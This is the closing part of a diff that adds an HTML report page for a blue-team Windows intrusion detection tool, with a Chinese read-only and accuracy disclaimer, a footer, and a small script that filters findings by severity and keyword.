+    <p>本报告由蓝队主机深度入侵检测工具（Windows 版）（BlueHuntWin v1.0.0）在目标主机本地只读采集后自动生成，未对系统做任何修改。工具基于特征与规则研判，可能存在误报或漏报（例如内存马、内核级 Rootkit、驱动级隐藏、加密流量等场景），报告结论仅供参考，请结合业务实际情况与人工分析综合判定。</p>
+  </div>
+</main>
+<footer><div class="wrap">
+  蓝队主机深度入侵检测工具（Windows 版） · BlueHuntWin v1.0.0　|　报告编号：BH-20261217_111725-DEMO-PC　|　生成时间：2026-12-17 11:18:16<br>
+  Host Deep Intrusion Detection Report (Windows) · Generated automatically · Read-only collection
+</div></footer>
+<script>
+(function(){
+  var sev = 'ALL', kw = '';
+  var btns = document.querySelectorAll('.fbtn');
+  var cards = document.querySelectorAll('.finding');
+  var mods = document.querySelectorAll('.module');
+  function apply(){
+    cards.forEach(function(c){
+      var s = c.getAttribute('data-sev');
+      var okSev = (sev === 'ALL' || s === sev);
+      var okKw = (!kw || c.textContent.toLowerCase().indexOf(kw) > -1);
+      c.style.display = (okSev && okKw) ? '' : 'none';
+    });
+    mods.forEach(function(m){
+      var all = m.querySelectorAll('.finding');
+      if (!all.length) return;
+      var vis = 0;
+      all.forEach(function(c){ if (c.style.display !== 'none') vis++; });
+      var tip = m.querySelector('.mod-empty-filter');
+      if (tip) tip.style.display = vis ? 'none' : '';
+    });
+  }
+  btns.forEach(function(b){
+    b.addEventListener('click', function(){
+      sev = b.getAttribute('data-sev');
+      btns.forEach(function(x){ x.classList.toggle('active', x === b); });
+      apply();
+    });
+  });
+  var inp = document.getElementById('kw');
+  if (inp) inp.addEventListener('input', function(){ kw = inp.value.trim().toLowerCase(); apply(); });
+})();
+</script>
+</body>
+</html>
